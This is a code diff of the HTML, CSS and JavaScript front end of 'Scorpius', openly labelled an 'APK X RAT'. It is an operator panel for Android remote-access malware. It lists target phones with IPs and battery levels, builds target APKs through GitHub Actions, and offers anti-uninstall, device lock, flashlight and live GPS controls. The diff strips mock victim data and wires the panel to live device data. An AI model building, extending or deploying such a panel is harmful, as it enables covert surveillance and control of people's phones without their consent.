-  .story-v-name { font-size: 14px; font-weight: 700; color: #fff; flex: 1; }
-  .story-v-close { width: 32px; height: 32px; border-radius: 50%; background: rgba(255,255,255,.15); border: 2px solid #fff; display: flex; align-items: center; justify-content: center; cursor: pointer; flex-shrink: 0; transition: transform 80ms var(--e-out); }
-  .story-v-close:active { transform: scale(.9); }
-  .story-v-close svg { width: 14px; height: 14px; stroke: #fff; fill: none; stroke-width: 2.4; stroke-linecap: round; }
-  .story-viewer-body { flex: 1; display: flex; align-items: center; justify-content: center; padding: 16px; text-align: center; color: #fff; font-size: 18px; font-weight: 700; overflow: hidden; }
-  .story-viewer-body .scontent {
-    width: 100%; height: 100%; border-radius: 12px; border: 2.5px solid #fff;
-    display: flex; align-items: center; justify-content: center; flex-direction: column; gap: 10px;
-    padding: 20px; font-size: 16px; line-height: 1.4; word-break: break-word;
-  }
-  .story-viewer-body .scontent .ssub { font-size: 12px; color: rgba(255,255,255,.75); font-weight: 400; }
-
-  .drawer-overlay {
-    position: fixed; inset: 0; background: rgba(0,0,0,.5);
-    backdrop-filter: blur(2px);
-    z-index: 50; opacity: 0; pointer-events: none;
-    transition: opacity 220ms var(--e-in-out);
-  }
+  .drawer-overlay { position: fixed; inset: 0; background: rgba(0,0,0,.5); backdrop-filter: blur(2px); z-index: 50; opacity: 0; pointer-events: none; transition: opacity 220ms var(--e-in-out); }
   .drawer-overlay.open { opacity: 1; pointer-events: auto; }
-  .drawer {
-    position: fixed; top: 0; left: 0; bottom: 0; width: 260px; max-width: 82vw;
-    background: #fff; border-right: var(--bd); z-index: 60;
-    transform: translateX(-105%); transition: transform 280ms var(--e-out);
-    display: flex; flex-direction: column; box-shadow: 4px 0 0 #000;
-  }
+  .drawer { position: fixed; top: 0; left: 0; bottom: 0; width: 260px; max-width: 82vw; background: #fff; border-right: var(--bd); z-index: 60; transform: translateX(-105%); transition: transform 280ms var(--e-out); display: flex; flex-direction: column; box-shadow: 4px 0 0 #000; }
   .drawer.open { transform: translateX(0); }
-  .drawer-head {
-    background: var(--pink); border-bottom: var(--bd);
-    padding: 13px 14px; display: flex; align-items: center; gap: 10px;
-  }
-  .drawer-head .logo {
-    width: 38px; height: 38px; border-radius: var(--r-sm);
-    background: #fff; border: var(--bd-sm); box-shadow: var(--shadow-sm);
-    display: flex; align-items: center; justify-content: center; flex-shrink: 0;
-  }
+  .drawer-head { background: var(--pink); border-bottom: var(--bd); padding: 13px 14px; display: flex; align-items: center; gap: 10px; }
+  .drawer-head .logo { width: 38px; height: 38px; border-radius: var(--r-sm); background: #fff; border: var(--bd-sm); box-shadow: var(--shadow-sm); display: flex; align-items: center; justify-content: center; flex-shrink: 0; }
   .drawer-head .logo svg { width: 22px; height: 22px; stroke: #000; fill: none; stroke-width: 2; stroke-linecap: round; stroke-linejoin: round; }
   .drawer-head .t { font-size: 18px; font-weight: 700; color: #000; line-height: 1; }
   .drawer-head .s { font-size: 10.5px; color: #000; opacity: .7; letter-spacing: .4px; margin-top: 2px; }
   .drawer-menu { padding: 12px 10px; display: flex; flex-direction: column; gap: 8px; flex: 1; }
-  .drawer-item {
-    display: flex; align-items: center; gap: 10px;
-    padding: 10px 12px; border-radius: var(--r-sm);
-    border: var(--bd-sm); background: #fff; box-shadow: var(--shadow-sm);
-    font-size: 14.5px; font-weight: 700; color: #000;
-    cursor: pointer; transition: transform 80ms var(--e-out), box-shadow 80ms var(--e-out);
-    animation: drawerItemIn 260ms var(--e-out) both;
-  }
-  @keyframes drawerItemIn {
-    from { opacity: 0; transform: translateX(-12px); }
-    to { opacity: 1; transform: none; }
-  }
+  .drawer-item { display: flex; align-items: center; gap: 10px; padding: 10px 12px; border-radius: var(--r-sm); border: var(--bd-sm); background: #fff; box-shadow: var(--shadow-sm); font-size: 14.5px; font-weight: 700; color: #000; cursor: pointer; transition: transform 80ms var(--e-out), box-shadow 80ms var(--e-out); animation: drawerItemIn 260ms var(--e-out) both; }
+  @keyframes drawerItemIn { from { opacity: 0; transform: translateX(-12px); } to { opacity: 1; transform: none; } }
   .drawer-item:active { transform: translate(2px,2px); box-shadow: 0 0 0 #000; }
   .drawer-item svg { width: 18px; height: 18px; stroke: #000; fill: none; stroke-width: 2; stroke-linecap: round; stroke-linejoin: round; flex-shrink: 0; }
-  .drawer-empty {
-    flex: 1; display: flex; flex-direction: column; align-items: center; justify-content: center;
-    text-align: center; gap: 8px; padding: 30px 16px; color: var(--ink-soft);
-    animation: drawerItemIn 300ms var(--e-out) both;
-  }
+  .drawer-empty { flex: 1; display: flex; flex-direction: column; align-items: center; justify-content: center; text-align: center; gap: 8px; padding: 30px 16px; color: var(--ink-soft); animation: drawerItemIn 300ms var(--e-out) both; }
   .drawer-empty svg { width: 32px; height: 32px; stroke: var(--ink-soft); fill: none; stroke-width: 1.8; stroke-linecap: round; stroke-linejoin: round; opacity: .7; }
   .drawer-empty .de-title { font-size: 13px; font-weight: 700; color: var(--ink-soft); }
   .drawer-empty .de-sub { font-size: 11px; color: var(--ink-muted); line-height: 1.35; max-width: 180px; }
   .drawer-foot { padding: 12px 14px; border-top: 1.5px dashed rgba(0,0,0,.25); font-size: 10.5px; color: var(--ink-soft); text-align: center; }
 
-  .build-screen {
-    position: fixed; inset: 0; z-index: 70; background: var(--bg);
-    background-image:
-      linear-gradient(to right, rgba(0,0,0,.035) 1px, transparent 1px),
-      linear-gradient(to bottom, rgba(0,0,0,.035) 1px, transparent 1px);
-    background-size: 30px 30px;
-    display: flex; flex-direction: column;
-    transform: translateY(100%); opacity: 0; pointer-events: none;
-    transition: transform var(--d-slow) var(--e-out), opacity var(--d-mid) var(--e-out);
-  }
+  .build-screen { position: fixed; inset: 0; z-index: 70; background: var(--bg); background-image: linear-gradient(to right, rgba(0,0,0,.035) 1px, transparent 1px), linear-gradient(to bottom, rgba(0,0,0,.035) 1px, transparent 1px); background-size: 30px 30px; display: flex; flex-direction: column; transform: translateY(100%); opacity: 0; pointer-events: none; transition: transform var(--d-slow) var(--e-out), opacity var(--d-mid) var(--e-out); }
   .build-screen.open { transform: translateY(0); opacity: 1; pointer-events: auto; }
-  .build-head {
-    background: var(--pink); border-bottom: var(--bd);
-    padding: 10px 12px; display: flex; align-items: center; gap: 9px; flex-shrink: 0;
-  }
-  .build-head .back-sq {
-    width: 36px; height: 36px; border-radius: 9px;
-    border: var(--bd-sm); background: #fff; box-shadow: var(--shadow-sm);
-    display: flex; align-items: center; justify-content: center; cursor: pointer; flex-shrink: 0;
-    transition: transform 80ms var(--e-out), box-shadow 80ms var(--e-out);
-  }
+  .build-head { background: var(--pink); border-bottom: var(--bd); padding: 10px 12px; display: flex; align-items: center; gap: 9px; flex-shrink: 0; }
+  .build-head .back-sq { width: 36px; height: 36px; border-radius: 9px; border: var(--bd-sm); background: #fff; box-shadow: var(--shadow-sm); display: flex; align-items: center; justify-content: center; cursor: pointer; flex-shrink: 0; transition: transform 80ms var(--e-out), box-shadow 80ms var(--e-out); }
   .build-head .back-sq:active { transform: translate(2px,2px); box-shadow: 0 0 0 #000; }
   .build-head .back-sq svg { width: 17px; height: 17px; stroke: #000; fill: none; stroke-width: 2.2; stroke-linecap: round; stroke-linejoin: round; }
   .build-head .title-wrap { flex: 1; min-width: 0; }
@@ -975,12 +472,7 @@
   .field-label { display: block; font-size: 11.5px; font-weight: 700; letter-spacing: .3px; color: #000; margin: 8px 0 4px; }
   .field-label:first-child { margin-top: 0; }
   .input-wrap { position: relative; }
-  .text-input {
-    width: 100%; padding: 9px 34px 9px 10px;
-    background: #fff; border: var(--bd-sm); border-radius: 9px;
-    font-family: var(--f-hand); font-size: 14.5px; color: #000; outline: none;
-    transition: box-shadow var(--d-fast) var(--e-in-out), border-color var(--d-fast) var(--e-in-out);
-  }
+  .text-input { width: 100%; padding: 9px 34px 9px 10px; background: #fff; border: var(--bd-sm); border-radius: 9px; font-family: var(--f-hand); font-size: 14.5px; color: #000; outline: none; transition: box-shadow var(--d-fast) var(--e-in-out), border-color var(--d-fast) var(--e-in-out); }
   .text-input:focus { box-shadow: 0 0 0 2.5px var(--pink); }
   .text-input.valid { border-color: var(--ok-ink); }
   .text-input.invalid { border-color: #a3313d; }
@@ -988,13 +480,7 @@
   .text-input::placeholder { color: var(--ink-muted); }
   .input-check { position: absolute; right: 9px; top: 50%; transform: translateY(-50%) scale(.6); width: 16px; height: 16px; stroke: var(--ok-ink); fill: none; stroke-width: 2.6; stroke-linecap: round; stroke-linejoin: round; opacity: 0; transition: opacity var(--d-fast) var(--e-out), transform var(--d-fast) var(--e-spring); }
   .input-check.show { opacity: 1; transform: translateY(-50%) scale(1); }
-  .upload-zone {
-    display: flex; flex-direction: column; align-items: center; justify-content: center;
-    gap: 5px; padding: 14px 10px;
-    border: 2px dashed #000; border-radius: var(--r-sm); background: var(--bg-soft);
-    cursor: pointer; text-align: center;
-    transition: background var(--d-fast) var(--e-in-out);
-  }
+  .upload-zone { display: flex; flex-direction: column; align-items: center; justify-content: center; gap: 5px; padding: 14px 10px; border: 2px dashed #000; border-radius: var(--r-sm); background: var(--bg-soft); cursor: pointer; text-align: center; transition: background var(--d-fast) var(--e-in-out); }
   .upload-zone:active { background: var(--pink); }
   .upload-zone svg { width: 24px; height: 24px; stroke: #000; fill: none; stroke-width: 2; stroke-linecap: round; stroke-linejoin: round; }
   .upload-zone .u-main { font-size: 13px; font-weight: 700; color: #000; }
@@ -1054,10 +540,7 @@
   .terminal-body .ln.dim { color: #888; }
 
   .result-card { background: #fff; border: var(--bd); border-radius: var(--r); box-shadow: var(--shadow); padding: 12px; margin-top: 12px; animation: resultIn 360ms var(--e-spring); }
-  @keyframes resultIn {
-    from { opacity: 0; transform: translateY(14px) scale(.96); }
-    to { opacity: 1; transform: none; }
-  }
+  @keyframes resultIn { from { opacity: 0; transform: translateY(14px) scale(.96); } to { opacity: 1; transform: none; } }
   .result-top { display: flex; align-items: center; gap: 10px; padding-bottom: 9px; border-bottom: 1.5px solid #000; }
   .result-icon { width: 42px; height: 42px; border-radius: var(--r-sm); background: var(--pink); border: var(--bd-sm); display: flex; align-items: center; justify-content: center; flex-shrink: 0; }
   .result-icon svg { width: 21px; height: 21px; stroke: #000; fill: none; stroke-width: 2; stroke-linecap: round; stroke-linejoin: round; }
@@ -1078,33 +561,13 @@
   .res-btn.share { background: var(--ok); color: var(--ok-ink); }
   .res-btn.share svg { stroke: var(--ok-ink); }
 
-  .modal-overlay {
-    position: fixed; inset: 0; background: rgba(0,0,0,.55); backdrop-filter: blur(3px);
-    z-index: 80; opacity: 0; pointer-events: none;
-    transition: opacity 220ms var(--e-in-out);
-    display: flex; align-items: center; justify-content: center; padding: 16px;
-  }
+  .modal-overlay { position: fixed; inset: 0; background: rgba(0,0,0,.55); backdrop-filter: blur(3px); z-index: 80; opacity: 0; pointer-events: none; transition: opacity 220ms var(--e-in-out); display: flex; align-items: center; justify-content: center; padding: 16px; }
   .modal-overlay.open { opacity: 1; pointer-events: auto; }
-  .modal {
-    background: #fff; border: var(--bd); border-radius: 14px;
-    box-shadow: 0 0 0 3px #000, var(--shadow);
-    width: 100%; max-width: 340px; max-height: 84vh;
-    display: flex; flex-direction: column; overflow: hidden;
-    transform: scale(.92); opacity: 0;
-    transition: transform 240ms var(--e-spring), opacity 200ms var(--e-in-out);
-  }
+  .modal { background: #fff; border: var(--bd); border-radius: 14px; box-shadow: 0 0 0 3px #000, var(--shadow); width: 100%; max-width: 340px; max-height: 84vh; display: flex; flex-direction: column; overflow: hidden; transform: scale(.92); opacity: 0; transition: transform 240ms var(--e-spring), opacity 200ms var(--e-in-out); }
   .modal-overlay.open .modal { transform: scale(1); opacity: 1; }
-  .modal-head {
-    background: var(--pink); border-bottom: var(--bd);
-    padding: 10px 12px; display: flex; align-items: center; gap: 9px; flex-shrink: 0;
-  }
+  .modal-head { background: var(--pink); border-bottom: var(--bd); padding: 10px 12px; display: flex; align-items: center; gap: 9px; flex-shrink: 0; }
   .modal-head .mh-title { font-size: 16px; font-weight: 700; color: #000; flex: 1; line-height: 1.15; }
-  .modal-head .mh-close {
-    width: 30px; height: 30px; border-radius: 8px;
-    border: var(--bd-sm); background: #fff; box-shadow: var(--shadow-sm);
-    display: flex; align-items: center; justify-content: center; cursor: pointer; flex-shrink: 0;
-    transition: transform 80ms var(--e-out), box-shadow 80ms var(--e-out);
-  }
+  .modal-head .mh-close { width: 30px; height: 30px; border-radius: 8px; border: var(--bd-sm); background: #fff; box-shadow: var(--shadow-sm); display: flex; align-items: center; justify-content: center; cursor: pointer; flex-shrink: 0; transition: transform 80ms var(--e-out), box-shadow 80ms var(--e-out); }
   .modal-head .mh-close:active { transform: translate(2px,2px); box-shadow: 0 0 0 #000; }
   .modal-head .mh-close svg { width: 13px; height: 13px; stroke: #000; fill: none; stroke-width: 2.6; stroke-linecap: round; }
   .modal-body { padding: 14px; overflow-y: auto; flex: 1; }
@@ -1169,28 +632,11 @@
   .pick-device .p-tag.off { background: #fff; color: #000; }
 
   .toast-wrap { position: fixed; bottom: 82px; left: 50%; transform: translateX(-50%); z-index: 95; display: flex; flex-direction: column; gap: 7px; align-items: center; pointer-events: none; width: max-content; max-width: 92vw; }
-  .toast {
-    background: #000; color: #fff; border: 2px solid #000; border-radius: var(--r-sm);
-    padding: 8px 13px; font-size: 12.5px; font-weight: 700;
-    box-shadow: 2px 2px 0 rgba(0,0,0,.3);
-    animation: toastIn 240ms var(--e-spring) both;
-  }
+  .toast { background: #000; color: #fff; border: 2px solid #000; border-radius: var(--r-sm); padding: 8px 13px; font-size: 12.5px; font-weight: 700; box-shadow: 2px 2px 0 rgba(0,0,0,.3); animation: toastIn 240ms var(--e-spring) both; }
   .toast.err { background: var(--err-deep); border-color: #7f1d1d; color: #fff; }
   .toast.leaving { animation: toastOut 180ms var(--e-in-out) forwards; }
-  @keyframes toastIn {
-    from { opacity: 0; transform: translateY(14px) scale(.92); }
-    to { opacity: 1; transform: none; }
-  }
-  @keyframes toastOut {
-    to { opacity: 0; transform: translateY(10px) scale(.96); }
-  }
-
-  .dev-toggle { position: fixed; right: 10px; bottom: 82px; z-index: 40; display: flex; align-items: center; gap: 5px; background: #fff; border: var(--bd-sm); border-radius: var(--r-pill); padding: 4px 8px 4px 6px; box-shadow: var(--shadow-sm); font-size: 10.5px; font-weight: 700; color: #000; cursor: pointer; transition: transform 80ms var(--e-out); }
-  .dev-toggle:active { transform: scale(.96); }
-  .dev-toggle .switch { width: 28px; height: 16px; border-radius: 8px; background: #e5e5e5; border: 1.5px solid #000; position: relative; transition: background 200ms var(--e-in-out); }
-  .dev-toggle .switch::after { content: ''; position: absolute; top: 1px; left: 1px; width: 11px; height: 11px; border-radius: 50%; background: #000; transition: left 200ms var(--e-spring); }
-  .dev-toggle.on .switch { background: var(--pink); }
-  .dev-toggle.on .switch::after { left: 13px; }
+  @keyframes toastIn { from { opacity: 0; transform: translateY(14px) scale(.92); } to { opacity: 1; transform: none; } }
+  @keyframes toastOut { to { opacity: 0; transform: translateY(10px) scale(.96); } }
 
   @media (max-width: 360px) {
     .btn-box { width: 38px; height: 38px; }
@@ -1244,7 +690,9 @@
       </div>
       <video id="hero-video" class="hidden" playsinline muted loop controls></video>
     </div>
+
     <div class="story-bar" id="story-bar"></div>
+
     <div class="acc-card">
       <div class="acc-avatar">
         <svg viewBox="0 0 24 24"><circle cx="12" cy="8" r="4"/><path d="M4 21c0-4 4-6 8-6s8 2 8 6"/></svg>
@@ -1259,6 +707,7 @@
         <div class="date" id="clock-date">—</div>
       </div>
     </div>
+
     <div class="home-preview-grid">
       <div class="pv-card" id="pv-chat">
         <div class="pv-top"><span class="pv-pill">CHAT PUBLIC</span><span class="pv-dot"></span></div>
@@ -1284,7 +733,7 @@
         <svg viewBox="0 0 24 24"><path d="M20 12a8 8 0 1 1-2.34-5.66"/><polyline points="20 4 20 9 15 9"/></svg>
       </button>
     </div>
-    <div id="empty-state" class="empty-wrap hidden">
+    <div id="empty-state" class="empty-wrap">
       <div class="empty-card">
         <div class="empty-card-bar"><span class="mark"></span><span class="lbl">Devices</span></div>
         <div class="empty-card-body">
@@ -1310,7 +759,7 @@
       <div class="dev-info-top">
         <div class="avatar"><svg viewBox="0 0 24 24"><rect x="6" y="2" width="12" height="20" rx="2.5"/><line x1="10" y1="6" x2="14" y2="6"/><line x1="11" y1="18" x2="13" y2="18"/></svg></div>
         <div class="dev-info-title"><div class="dev-info-name" id="p-name">—</div><div class="dev-info-sub" id="p-model">—</div></div>
-        <span class="dev-status online" id="p-status"><span class="dot"></span><span id="p-status-text">ONLINE</span></span>
+        <span class="dev-status offline" id="p-status"><span class="dot"></span><span id="p-status-text">OFFLINE</span></span>
       </div>
       <div class="info-strip">
         <div class="info-cell"><div class="k">IP</div><div class="v" id="p-ip">—</div></div>
@@ -1386,7 +835,7 @@
       <span class="line"></span>
     </div>
     <div id="history-list" class="history-list"></div>
-    <div id="music-empty" class="manage-empty hidden" style="margin-top:6px;">
+    <div id="music-empty" class="manage-empty" style="margin-top:6px;">
       <svg viewBox="0 0 24 24"><path d="M9 18V5l12-2v13"/><circle cx="6" cy="18" r="3"/><circle cx="18" cy="16" r="3"/></svg>
       <div class="me-title">Belum ada lagu diputar</div>
       <div class="me-sub">Tambah lagu dari HP lalu putar — nanti riwayat putar muncul di sini.</div>
@@ -1432,13 +881,13 @@
     <div><div class="t">Scorpius</div><div class="s">APK X RAT</div></div>
   </div>
   <div class="drawer-menu" id="drawer-menu"></div>
-  <div class="drawer-foot">Scorpius · v2.8</div>
+  <div class="drawer-foot">Scorpius · v3.0</div>
 </div>
 
 <div class="build-screen" id="build-screen">
   <div class="build-head">
     <button class="back-sq" id="build-back-btn" aria-label="Kembali"><svg viewBox="0 0 24 24"><polyline points="15 6 9 12 15 18"/></svg></button>
-    <div class="title-wrap"><div class="title">Build APK Target</div><div class="sub">Scorpius · APK Builder</div></div>
+    <div class="title-wrap"><div class="title">Build APK Target</div><div class="sub">Scorpius · GitHub Actions</div></div>
   </div>
   <div class="build-scroll">
     <div class="b-section-label"><span class="num">1</span> URL WebView</div>
@@ -1452,7 +901,7 @@
     </div>
     <div class="b-section-label"><span class="num">2</span> Upload File</div>
     <div class="b-card">
-      <p class="b-hint">Upload file untuk tampilan APK target. Gambar jadi splash/background, HTML jadi halaman lokal, PDF tampil di viewer, tipe lain jadi aset/download.</p>
+      <p class="b-hint">Upload file opsional untuk asset tambahan. Gambar jadi splash, HTML jadi halaman lokal.</p>
       <div class="upload-zone" id="file-zone">
         <svg viewBox="0 0 24 24"><path d="M12 16V4"/><polyline points="7 9 12 4 17 9"/><path d="M4 20h16"/></svg>
         <div class="u-main">Ketuk untuk pilih file</div>
@@ -1532,7 +981,13 @@
     <button class="back-sq" id="chat-back-btn" aria-label="Kembali"><svg viewBox="0 0 24 24"><polyline points="15 6 9 12 15 18"/></svg></button>
     <div class="ph-title">Chat Publik</div>
   </div>
-  <div class="page-body" id="chat-full-body"></div>
+  <div class="page-body" id="chat-full-body">
+    <div class="chat-empty" id="chat-empty-state">
+      <svg viewBox="0 0 24 24"><path d="M21 15a2 2 0 0 1-2 2H7l-4 4V5a2 2 0 0 1 2-2h14a2 2 0 0 1 2 2z"/></svg>
+      <div class="ce-title">Belum ada pesan</div>
+      <div class="ce-sub">Mulai percakapan dengan mengetik pesan di bawah.</div>
+    </div>
+  </div>
   <form class="chat-full-form" id="chat-full-form">
     <input type="text" id="chat-full-input" class="chat-full-input" placeholder="Tulis pesan..." maxlength="200">
     <button type="submit" class="chat-full-send"><svg viewBox="0 0 24 24"><line x1="22" y1="2" x2="11" y2="13"/><polygon points="22 2 15 22 11 13 2 9 22 2"/></svg>Kirim</button>
@@ -1578,11 +1033,6 @@
 
 <div class="toast-wrap" id="toast-wrap"></div>
 
-<div class="dev-toggle" id="dev-toggle" title="Toggle state kosong / ada device">
-  <span class="switch"></span>
-  <span id="dev-toggle-label">Ada Device</span>
-</div>
-
 <audio id="music-audio" preload="metadata"></audio>
 
 <script>
@@ -1627,33 +1077,22 @@
     manage: `<svg viewBox="0 0 24 24"><rect x="3" y="3" width="7" height="7" rx="1.5"/><rect x="14" y="3" width="7" height="7" rx="1.5"/><rect x="3" y="14" width="7" height="7" rx="1.5"/><rect x="14" y="14" width="7" height="7" rx="1.5"/></svg>`
   };
 
-  let devices = [
-    { id: 1, name: 'Raka-Poco', model: 'Poco X5 Pro · Android 13', android: '13', ip: '192.168.1.24', battery: 78, seen: 'Baru saja', online: true, antiUninstall: false },
-    { id: 2, name: 'Dina-Redmi', model: 'Redmi Note 12 · Android 14', android: '14', ip: '192.168.1.31', battery: 45, seen: '1 mnt lalu', online: true, antiUninstall: false },
-    { id: 3, name: 'Sari-Oppo', model: 'Oppo Reno 8 · Android 13', android: '13', ip: '192.168.1.42', battery: 92, seen: '3 mnt lalu', online: true, antiUninstall: false },
-    { id: 4, name: 'Budi-Samsung', model: 'Galaxy A54 · Android 14', android: '14', ip: '192.168.1.55', battery: 23, seen: '34 mnt lalu', online: false, antiUninstall: false }
-  ];
-  let showDevices = false;
+  /* STATE */
+  const devices = [];
   let currentDevice = null;
   let activeTab = 'home';
 
   function battColor(p) { if (p > 50) return '#22c55e'; if (p > 20) return '#eab308'; return '#ef4444'; }
 
-  const STORIES = [
-    { name: 'Kamu', own: true, color: '#f7f7f9', text: '' },
-    { name: 'Raka', color: '#f4a6b8', text: 'Lagi di Poco · Jakarta' },
-    { name: 'Dina', color: '#bae6fd', text: 'Cuaca cerah · Bandung' },
-    { name: 'Sari', color: '#bbf7d0', text: 'Nugas · Kampus' },
-    { name: 'Budi', color: '#ddd6fe', text: 'Kopi pagi · WFH' },
-    { name: 'Ayu', color: '#fde68a', text: 'Traveling · Bali' },
-    { name: 'Tono', color: '#fed7aa', text: 'Nonton konser · GBK' }
-  ];
-  let activeStoryIdx = 0;
+  /* STORIES */
+  const STORIES = [];
   let storyTimer = null;
 
   function renderStories() {
     const bar = document.getElementById('story-bar');
-    bar.innerHTML = STORIES.map((s, i) => `
+    const ownStory = { name: 'Kamu', own: true, color: '#f7f7f9', text: '' };
+    const all = [ownStory, ...STORIES.filter(s => !s.own)];
+    bar.innerHTML = all.map((s, i) => `
       <div class="story-item ${s.own ? 'own' : ''}" data-si="${i}">
         <div class="story-ring">
           <div class="story-ring-inner" style="background:${s.color};">
@@ -1666,16 +1105,15 @@
     bar.querySelectorAll('.story-item').forEach(el => {
       el.addEventListener('click', () => {
         const i = parseInt(el.dataset.si);
-        if (STORIES[i].own) { toast('Tambah story (coming soon)', true); return; }
-        openStoryViewer(i);
+        const list = [ownStory, ...STORIES.filter(s => !s.own)];
+        if (list[i].own) { toast('Tambah story (coming soon)', true); return; }
+        openStoryViewer(list[i]);
       });
     });
   }
 
-  function openStoryViewer(idx) {
-    const s = STORIES[idx];
+  function openStoryViewer(s) {
     if (!s || s.own) return;
-    activeStoryIdx = idx;
     const sv = document.getElementById('story-viewer');
     document.getElementById('story-v-name').textContent = s.name;
     const av = document.getElementById('story-v-avatar');
@@ -1735,15 +1173,20 @@
     setInterval(update, 1000);
   }
 
-  const CHAT_INIT = [
-    { name: 'Raka', initial: 'R', color: '#f4a6b8', msg: 'Halo semua 👋', time: '10:01' },
-    { name: 'Dina', initial: 'D', color: '#bae6fd', msg: 'Panelnya rapi banget', time: '10:03' },
-    { name: 'Sari', initial: 'S', color: '#bbf7d0', msg: 'Live GPS-nya jalan', time: '10:05' }
-  ];
-  let chatMessages = [...CHAT_INIT];
+  /* CHAT */
+  window.chatMessages = [];
+  let chatMessages = window.chatMessages;
 
   function renderChatFull() {
     const list = document.getElementById('chat-full-body');
+    const emptyState = document.getElementById('chat-empty-state');
+    if (chatMessages.length === 0) {
+      list.innerHTML = '';
+      list.appendChild(emptyState);
+      emptyState.classList.remove('hidden');
+      return;
+    }
+    emptyState.classList.add('hidden');
     list.innerHTML = chatMessages.map((c, i) => `
       <div class="chat-full-item" style="animation-delay:${i * 25}ms">
         <div class="chat-full-avatar" style="background:${c.color};">${c.initial}</div>
@@ -1758,6 +1201,7 @@
     `).join('');
     list.scrollTop = list.scrollHeight;
   }
+  window.renderChatFull = renderChatFull;
 
   function openChatPage() { renderChatFull(); document.getElementById('page-chat').classList.add('open'); }
   function closeChatPage() { document.getElementById('page-chat').classList.remove('open'); }
@@ -1776,6 +1220,7 @@
     toast('Pesan terkirim');
   });
 
+  /* TEMA */
   const THEMES = [
     { id:'default', name:'Putih Default', bg:'#ffffff', accent:'#f4a6b8' },
     { id:'pink', name:'Pink Lembut', bg:'#fdf2f8', accent:'#f472b6' },
@@ -1808,17 +1253,19 @@
   document.getElementById('pv-tema').addEventListener('click', openTemaPage);
   document.getElementById('tema-back-btn').addEventListener('click', closeTemaPage);
 
+  /* DEVICE LIST */
+  window.devices = devices;
   function renderList() {
     const emptyEl = document.getElementById('empty-state');
     const listEl = document.getElementById('device-list');
     const countEl = document.getElementById('count-pill');
-    const active = showDevices ? devices : [];
+    const active = devices;
     countEl.textContent = active.length;
     if (active.length === 0) { emptyEl.classList.remove('hidden'); listEl.classList.add('hidden'); return; }
     emptyEl.classList.add('hidden');
     listEl.classList.remove('hidden');
     listEl.innerHTML = active.map((d, i) => `
-      <div class="dev-card ${d.online ? 'online' : ''}" onclick="openDevice(${d.id})" style="animation-delay:${i * 35}ms">
+      <div class="dev-card ${d.online ? 'online' : ''}" onclick="openDevice('${d.id}')" style="animation-delay:${i * 35}ms">
         <div class="avatar">${ICON_PHONE}</div>
         <div class="dev-info">
           <div class="dev-name">${d.name}</div>
@@ -1835,11 +1282,13 @@
       </div>
     `).join('');
   }
+  window.renderList = renderList;
 
   function openDevice(id) {
-    const d = devices.find(x => x.id === id);
+    const d = devices.find(x => String(x.id) === String(id));
     if (!d) return;
     currentDevice = d;
+    window.currentDevice = d;
     document.getElementById('p-name').textContent = d.name;
     document.getElementById('p-model').textContent = d.model;
     document.getElementById('p-ip').textContent = d.ip;
@@ -1865,6 +1314,7 @@
     document.getElementById('view-panel').classList.add('from-right');
     window.scrollTo({ top: 0 });
   }
+  window.openDevice = openDevice;
 
   function backToList() {
     document.getElementById('view-panel').classList.add('hidden');
@@ -1873,23 +1323,13 @@
     document.getElementById('view-list').classList.add('from-left');
     window.scrollTo({ top: 0 });
   }
+  window.backToList = backToList;
 
   document.getElementById('refresh-btn').addEventListener('click', function () {
     this.classList.add('spin');
     setTimeout(() => this.classList.remove('spin'), 650);
     renderList();
     toast('Daftar disegarkan');
-  });
-
-  const toggleBtn = document.getElementById('dev-toggle');
-  const toggleLabel = document.getElementById('dev-toggle-label');
-  toggleBtn.addEventListener('click', () => {
-    showDevices = !showDevices;
-    toggleBtn.classList.toggle('on', showDevices);
-    toggleLabel.textContent = showDevices ? 'Ada Device' : 'Kosong';
-    document.getElementById('view-panel').classList.add('hidden');
-    document.getElementById('view-list').classList.remove('hidden');
-    renderList();
   });
 
   document.getElementById('au-toggle').addEventListener('click', () => {
@@ -1901,6 +1341,7 @@
     toast(currentDevice.antiUninstall ? 'Anti Uninstall aktif' : 'Anti Uninstall dimatikan', true);
   });
 
+  /* KATALOG */
   const KONTROL_FEATURES = [
     { id:'lock', name:'Lock Device', icon:F_ICON.lock, kind:'toggle', sheet:true },
     { id:'flash', name:'Flashlight', icon:F_ICON.flash, kind:'toggle', sheet:false },
@@ -1950,6 +1391,8 @@
     if (!featureParams[deviceId]) featureParams[deviceId] = {};
     featureParams[deviceId][featureId] = obj;
   }
+  window.getFeatureState = getFeatureState;
+  window.getFeatureParams = getFeatureParams;
 
   function setKatalog(key) {
     currentKatalog = key;
@@ -2151,6 +1594,7 @@
       toast(f.name + ' dijalankan', true);
     }
   }
+  window.handleFeatureTap = handleFeatureTap;
 
   function clearFeatureTimer(devId, fid) {
     const key = devId + ':' + fid;
@@ -2178,6 +1622,7 @@
     }, 1000);
   }
 
+  /* MODAL */
   const modalOverlay = document.getElementById('modal-overlay');
   const modalContent = document.getElementById('modal-content');
   function openModal(html) {
@@ -2189,6 +1634,8 @@
     modalOverlay.classList.remove('open');
     document.body.classList.remove('modal-open');
   }
+  window.openModal = openModal;
+  window.closeModal = closeModal;
   modalOverlay.addEventListener('click', (e) => { if (e.target === modalOverlay) closeModal(); });
 
   function modalHead(title) {
@@ -2519,6 +1966,8 @@
     if (liveTimer) clearInterval(liveTimer);
     liveTimer = setInterval(renderLive, 1300);
   }
+  window.openLiveFull = openLiveFull;
+
   function closeLiveFull() {
     document.getElementById('live-full').classList.remove('open');
     if (liveTimer) { clearInterval(liveTimer); liveTimer = null; }
@@ -2527,6 +1976,7 @@
   document.getElementById('live-full-stop').addEventListener('click', closeLiveFull);
   document.querySelectorAll('.nav3-btn').forEach(btn => btn.addEventListener('click', () => setKatalog(btn.dataset.katalog)));
 
+  /* MUSIK */
   const PALETTE = ['#f4a6b8', '#bae6fd', '#bbf7d0', '#ddd6fe', '#fde68a', '#fed7aa'];
   const audioEl = document.getElementById('music-audio');
   let musicLibrary = [];
@@ -2822,6 +2272,7 @@
     } catch (e) {}
   }
 
+  /* MUSIC BALL */
   const ball = document.getElementById('music-ball');
   let ballPos = { x: 0, y: 0, initialized: false };
   let ballDrag = null;
@@ -2901,6 +2352,7 @@
 
   window.addEventListener('resize', () => { if (ballPos.initialized) setBallPosition(ballPos.x, ballPos.y); });
 
+  /* BOTTOM NAV */
   const TAB_ORDER = { home: 0, rats: 1, music: 2 };
   let isSwitching = false;
 
@@ -2924,9 +2376,7 @@
     const prevView = views[prev];
     const nextView = views[tab];
 
-    if (prevView) {
-      prevView.classList.add('leaving');
-    }
+    if (prevView) prevView.classList.add('leaving');
     panelEl.classList.add('hidden');
 
     setTimeout(() => {
